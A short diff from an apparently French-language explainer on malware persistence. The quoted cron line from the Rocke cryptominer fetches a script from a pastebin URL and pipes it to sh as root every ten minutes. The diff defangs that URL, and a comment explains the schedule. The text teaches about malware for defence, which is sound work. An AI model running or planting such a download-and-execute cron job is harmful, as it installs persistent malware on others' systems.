@@ -26,7 +26,7 @@ Exemples réels :
 ```
 
 ```bash title="Rocke (mineur) : retélécharge son script toutes les 10 minutes, en root"
-echo "*/10 * * * root (curl https://pastebin.com/raw/1NtRkBc3) | sh" > /etc/cron.d/root
+echo "*/10 * * * root (curl hxxps[://]pastebin[.]com/raw/1NtRkBc3) | sh" > /etc/cron.d/root
 ```
 
 `*/10` : toutes les 10 minutes, sans doute pour se réinstaller vite si l'équipe informatique supprime ses fichiers.
